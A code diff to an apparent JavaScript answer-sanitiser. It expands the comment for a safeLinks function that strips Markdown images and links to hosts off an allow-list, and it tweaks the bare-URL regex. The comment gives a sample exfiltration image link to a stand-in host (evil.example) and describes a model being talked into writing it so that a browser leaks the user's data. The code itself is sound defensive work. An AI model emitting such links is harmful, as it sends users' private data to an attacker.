@@ -39,8 +39,15 @@ export function fencePassages(passages, options) {
 
 // Removes from an answer every Markdown image, and every link whose host isn't one of allowedHosts:
 // a model talked into writing ![x](https://evil.example/?d=<your data>) leaks the data the moment a
-// browser renders it. A removed link keeps its text; a removed image leaves nothing. Bare URLs to
-// other hosts become "[link removed]", the punctuation after one kept. Returns { text, removed }, removed the URLs taken out, in order.
+// browser renders it. A host is allowed only when the URL's hostname is exactly one on the list (so
+// notes.example.evil.example and evilnotes.example are not notes.example). In three passes:
+// 1. every image ![alt](url ...) is removed, leaving nothing;
+// 2. every link [text](url ...) to a host not allowed becomes its text;
+// 3. every bare http:// or https:// URL to a host not allowed, anywhere (after a space, a quote or a
+//    bracket), becomes "[link removed]", the punctuation after it kept.
+// A link's or image's URL ends at the first space (a title may follow it). Returns { text, removed },
+// removed the URLs taken out: the images', then the links', then the bare ones, each in the order they
+// appear.
 //
 // TODO (Step 2).
 export function safeLinks(answer, { allowedHosts = [] } = {}) {
@@ -61,7 +68,7 @@ export function safeLinks(answer, { allowedHosts = [] } = {}) {
     removed.push(url);
     return label;
   });
-  text = text.replace(/(?<![(\w])https?:\/\/[^\s)\]]+?(?=[.,;:!?]*(?:\s|$|[)\]]))/g, (url) => {
+  text = text.replace(/(?<!\w)https?:\/\/[^\s)\]]+?(?=[.,;:!?'"]*(?:\s|$|[)\]'"]))/g, (url) => {
     if (allowed(url)) return url;
     removed.push(url);
     return '[link removed]';
